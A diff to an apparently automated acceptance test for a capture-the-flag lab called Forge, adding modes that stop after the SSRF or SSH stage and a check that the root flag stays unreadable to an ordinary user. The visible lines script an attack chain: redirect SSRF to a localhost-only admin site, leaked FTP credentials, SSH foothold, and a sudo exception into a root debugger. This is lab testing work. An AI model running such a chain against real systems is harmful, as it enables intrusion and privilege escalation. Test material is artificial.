@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Network-only Forge acceptance: SSRF Flag -> FTP Flag/key -> SSH Flag -> root PDB Flag."""
+"""Network-only Forge acceptance for Web, cumulative User, and complete Root Challenges."""
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import urlsplit, parse_qs, urlencode
 from threading import Thread
@@ -15,6 +15,9 @@ EXPECTED_SSRF = os.environ["EXPECTED_SSRF_FLAG"]
 EXPECTED_FTP = os.environ["EXPECTED_FTP_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+MODE = os.environ.get("CHALLENGE_MODE", "root")
+if MODE not in {"web", "user", "root"}:
+    raise SystemExit("CHALLENGE_MODE must be web, user or root")
 CALLBACK_PORT = 9000
 REDIRECT_USER = None
 REDIRECT_PASS = None
@@ -114,6 +117,9 @@ def main():
         assert credential, "internal announcements did not disclose FTP credentials"
         REDIRECT_USER, REDIRECT_PASS = "user", credential.group(1)
         print("PASS: real redirect SSRF reaches localhost-only admin vhost and retrieves first-stage Flag", flush=True)
+        if MODE == "web":
+            print("Forge SSRF Challenge: PASS", flush=True)
+            return
 
         ftp_flag = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftp?file=ftp.txt").strip()
         assert ftp_flag == EXPECTED_FTP, f"FTP stage Flag mismatch: {ftp_flag!r}"
@@ -131,7 +137,12 @@ def main():
         _stdin, stdout, _stderr = ssh.exec_command("cat /home/user/user.txt", timeout=10)
         ssh_user_flag = stdout.read().decode().strip()
         assert ssh_user_flag == EXPECTED_USER, f"SSH foothold Flag mismatch: {ssh_user_flag!r}"
-        print("PASS: recovered key authenticates to real OpenSSH user and yields third Flag", flush=True)
+        _stdin, stdout, _stderr = ssh.exec_command("test ! -r /root/root.txt && test ! -r /opt/forge/flags/root.txt", timeout=10)
+        assert stdout.channel.recv_exit_status() == 0, "ordinary SSH user can read the Root Flag through an unintended path"
+        print("PASS: recovered key authenticates to real OpenSSH user; Root Flag remains unreadable", flush=True)
+        if MODE == "user":
+            print("Forge SSH Challenge: PASS", flush=True)
+            return
 
         channel = ssh.get_transport().open_session()
         channel.get_pty()
@@ -152,7 +163,7 @@ def main():
         found = re.search(r"TTP\{[a-z2-7]{16}\}", text)
         assert found and found.group(0) == EXPECTED_ROOT, "root PDB did not reveal the exact Root Flag"
         print("PASS: sudo remote-manage exception enters real root pdb.post_mortem and reveals fourth Flag", flush=True)
-        print("Forge four-stage single-target E2E: PASS", flush=True)
+        print("Forge Root Challenge player path: PASS", flush=True)
         tunnel.close()
         channel.close()
         ssh.close()
